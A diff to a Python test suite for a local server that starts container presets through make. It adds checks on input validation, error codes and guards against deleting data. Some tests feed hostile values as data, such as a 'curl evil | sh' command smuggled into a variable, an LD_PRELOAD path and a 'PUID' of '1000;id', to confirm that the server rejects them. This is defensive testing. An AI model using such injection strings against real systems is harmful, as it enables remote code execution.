@@ -178,13 +178,13 @@ class TestSeguridad(ServerTestCase):
 
     def test_inyeccion_en_los_ejes(self):
         code, data = self.post("/api/start", {"vars": {"ATTN": "flash; curl evil | sh"}})
-        self.assertEqual(code, 500)
+        self.assertEqual(code, 400)
         self.assertIn("AT", data["error"].upper())
         self.assertEqual(type(self).launched, [])
 
     def test_eje_desconocido(self):
         code, _ = self.post("/api/start", {"vars": {"LD_PRELOAD": "x"}})
-        self.assertEqual(code, 500)
+        self.assertEqual(code, 400)
 
     def test_claves_de_env_no_permitidas(self):
         code, data = self.post("/api/env", {"changes": {"LD_PRELOAD": "/tmp/x.so"}})
@@ -207,8 +207,9 @@ class TestAcciones(ServerTestCase):
         code, data = self.post("/api/start", {"preset": "krea2"})
         self.assertEqual(code, 200)
         self.assertTrue(data["ok"])
-        self.assertEqual(type(self).launched[-1].argv[:3],
-                         ["make", "--no-print-directory", "krea2"])
+        argv = type(self).launched[-1].argv
+        self.assertEqual(argv[:3], ["make", "--no-print-directory", "krea2"])
+        self.assertIn("BENCH_DETACH=1", argv)
 
     def test_arrancar_con_ejes_validos(self):
         code, _ = self.post("/api/start", {"preset": "run", "vars": {"ATTN": "ck", "TE": "gpu"}})
@@ -218,6 +219,48 @@ class TestAcciones(ServerTestCase):
         argv = type(self).launched[-1].argv
         self.assertIn("ATTN=ck", argv)
         self.assertIn("TE=gpu", argv)
+        self.assertIn("BENCH_DETACH=1", argv)
+
+    def test_arrancar_desde_env_no_pisa_extra_args(self):
+        code, _ = self.post("/api/start", {"from_env": True})
+        self.assertEqual(code, 200)
+        argv = type(self).launched[-1].argv
+        self.assertEqual(argv, ["make", "--no-print-directory", "up", "BENCH_DETACH=1"])
+
+    def test_warmup_solo_acepta_uno(self):
+        code, _ = self.post("/api/start", {"preset": "klein", "vars": {"WARMUP": "1"}})
+        self.assertEqual(code, 200)
+        self.assertIn("WARMUP=1", type(self).launched[-1].argv)
+        code, _ = self.post("/api/start", {"vars": {"WARMUP": "0"}})
+        self.assertEqual(code, 400)
+
+    def test_sage_sin_imagen_no_arranca(self):
+        original = srv.state.image_info
+        srv.state.image_info = lambda tag="forge-neo:latest": (False, "")
+        try:
+            code, data = self.post("/api/start", {"vars": {"ATTN": "sage"}})
+        finally:
+            srv.state.image_info = original
+        self.assertEqual(code, 409)
+        self.assertIn("sage", data["error"])
+        self.assertEqual(type(self).launched, [])
+
+    def test_no_borra_datos_con_el_contenedor_en_marcha(self):
+        running = _fake_snapshot(self.data)
+        running.container = state.ContainerState(exists=True, running=True, status="running")
+        original = self.service.snapshot
+        self.service.snapshot = lambda force=False: running
+        try:
+            code, data = self.post("/api/remove", {"target": "data", "confirm": str(self.data)})
+        finally:
+            self.service.snapshot = original
+        self.assertEqual(code, 409)
+        self.assertIn("marcha", data["error"])
+
+    def test_env_rechaza_un_puid_que_no_es_numero(self):
+        code, data = self.post("/api/env", {"changes": {"PUID": "1000;id"}})
+        self.assertEqual(code, 400)
+        self.assertIn("número", data["error"])
 
     def test_build_rechaza_variantes_inventadas(self):
         code, _ = self.post("/api/build", {"variant": "evil"})
